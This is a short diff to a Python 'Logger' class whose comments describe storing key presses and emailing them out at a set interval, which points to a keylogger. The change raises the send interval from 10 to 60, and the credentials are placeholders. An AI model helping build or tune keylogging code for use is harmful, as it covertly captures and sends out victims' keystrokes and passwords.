@@ -18,7 +18,7 @@ class Logger:
 #also sent interval for how often to send email
     EMAIL_ADDRESS = "youremail@gmail.com"
     EMAIL_PASSWORD = "yourpassword"
-    TIME_INTERVAL = 10
+    TIME_INTERVAL = 60
 #creates a log variable to store the key presses
     def __init__(self):
         self.log = ""
